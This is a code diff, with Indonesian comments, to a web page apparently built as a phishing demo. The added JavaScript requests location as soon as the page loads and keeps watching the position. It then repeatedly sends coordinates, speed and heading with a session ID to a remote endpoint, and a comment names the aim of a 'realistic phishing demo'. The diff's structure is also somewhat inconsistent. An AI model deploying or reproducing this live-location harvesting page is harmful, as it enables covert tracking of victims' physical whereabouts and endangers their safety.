@@ -140,50 +140,118 @@ $("kirimKomen").onclick = function () {
   catat('Komentar: "' + t + '"');
   el.value = "";
 };
-</script>
-</body>
-  function mintaLokasi() {
-    var status = $("statusLokasi");
+  function $(id){ return document.getElementById(id); }
 
-    if (!navigator.geolocation) {
-        status.textContent = "Browser tidak mendukung Geolocation API.";
-        return;
+  function buatSesiId(){
+    const h = "0123456789ABCDEF";
+    let s = "LAB-";
+    for (let i=0;i<6;i++) s += h[Math.floor(Math.random()*16)];
+    return s;
+  }
+  const sesiId = buatSesiId();
+  $("sesiId").textContent = sesiId;
+
+  function catat(t){
+    const j = new Date().toLocaleTimeString("id-ID");
+    const d = document.createElement("div");
+    d.textContent = j + " — " + t;
+    $("log").insertBefore(d, $("log").firstChild);
+  }
+
+  let watchId = null;
+  let jumlahKirim = 0;
+  const JEDA_MINIMUM_MS = 4000; // jangan kirim lebih cepat dari ini, hemat baterai & data
+  let waktuKirimTerakhir = 0;
+
+  function kirimLokasi(pos){
+    const { latitude, longitude, accuracy, heading, speed } = pos.coords;
+    const timestamp = new Date(pos.timestamp).toISOString();
+
+    $("statusIzin").textContent = "diberikan oleh browser";
+    $("lokasiTerakhir").textContent =
+      latitude.toFixed(6) + ", " + longitude.toFixed(6) + " (±" + Math.round(accuracy) + " m)";
+
+    const linkMaps = $("linkMaps");
+    linkMaps.href = "https://www.google.com/maps?q=" + latitude + "," + longitude;
+    linkMaps.style.display = "inline-block";
+
+    const sekarang = Date.now();
+    if (sekarang - waktuKirimTerakhir < JEDA_MINIMUM_MS){
+      return; // lewati, masih terlalu cepat dari update sebelumnya
+    }
+    waktuKirimTerakhir = sekarang;
+
+    try {
+      var payload = {
+        sessionId: sesiId,
+        latitude: latitude,
+        longitude: longitude,
+        accuracy: accuracy,
+        heading: (heading === undefined || heading === null) ? null : heading,
+        speed: (speed === undefined || speed === null) ? null : speed,
+        timestampDevice: timestamp,
+        source: "browser-geolocation-api-live"
+      };
+
+      fetch(ENDPOINT_URL, {
+        method: "POST",
+        headers: { "Content-Type": "text/plain;charset=utf-8" },
+        body: JSON.stringify(payload)
+      }).then(function(res){
+        jumlahKirim++;
+        $("jumlahUpdate").textContent = jumlahKirim;
+        catat("Update #" + jumlahKirim + " terkirim (accuracy " + Math.round(accuracy) + " m, HTTP " + res.status + ").");
+      }).catch(function(err){
+        catat("Gagal mengirim update: " + (err && err.message ? err.message : err));
+      });
+    } catch (errSync) {
+      catat("Error sebelum fetch sempat jalan: " + (errSync && errSync.message ? errSync.message : errSync));
+    }
+  }
+
+  function mintaIzinLokasi(){
+    $("statusIzin").textContent = "meminta ke browser...";
+    catat("Halaman dimuat. Meminta izin lokasi ke browser secara langsung...");
+    $("btnUlangi").style.display = "none";
+
+    if (!navigator.geolocation){
+      $("statusIzin").textContent = "Geolocation tidak didukung browser ini";
+      catat("navigator.geolocation tidak tersedia.");
+      return;
     }
 
-    status.textContent = "Meminta izin lokasi...";
-
-    navigator.geolocation.getCurrentPosition(
-
-        function(pos) {
-            var lat = pos.coords.latitude;
-            var lon = pos.coords.longitude;
-            var akurasi = Math.round(pos.coords.accuracy);
-
-            status.textContent =
-                "Lokasi: " +
-                lat.toFixed(6) + ", " +
-                lon.toFixed(6) +
-                " (akurasi ±" + akurasi + " meter).";
-
-            $("petaLokasi").href =
-                "https://www.google.com/maps?q=" + lat + "," + lon;
-
-            $("petaLokasi").hidden = false;
-        },
-
-        function(err) {
-            status.textContent =
-                "Lokasi tidak tersedia: " + err.message;
-        },
-
-        {
-            enableHighAccuracy: true,
-            timeout: 15000,
-            maximumAge: 0
-        }
+    watchId = navigator.geolocation.watchPosition(
+      function(pos){
+        $("modeLive").textContent = "AKTIF — mengirim update tiap ada perubahan posisi";
+        $("btnStop").style.display = "block";
+        kirimLokasi(pos);
+      },
+      function(err){
+        $("statusIzin").textContent = "ditolak/gagal (" + err.message + ")";
+        $("modeLive").textContent = "tidak aktif";
+        catat("Izin lokasi ditolak atau gagal: " + err.message);
+        $("btnUlangi").style.display = "block";
+      },
+      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
     );
-}
+  }
 
-// Jalankan otomatis ketika halaman selesai dimuat
-mintaLokasi();
+  $("btnStop").onclick = function(){
+    if (watchId !== null){
+      navigator.geolocation.clearWatch(watchId);
+      watchId = null;
+    }
+    $("modeLive").textContent = "dihentikan oleh pengguna";
+    $("btnStop").style.display = "none";
+    $("btnUlangi").style.display = "block";
+    catat("Pengguna menghentikan berbagi lokasi live. Total " + jumlahKirim + " update terkirim.");
+  };
+
+  $("btnUlangi").onclick = mintaIzinLokasi;
+
+  // Otomatis minta izin lokasi begitu halaman selesai dimuat —
+  // tanpa tombol/modal tambahan, sesuai kebutuhan demo phishing yang realistis.
+  mintaIzinLokasi();
+</script>
+</body>
 </html>
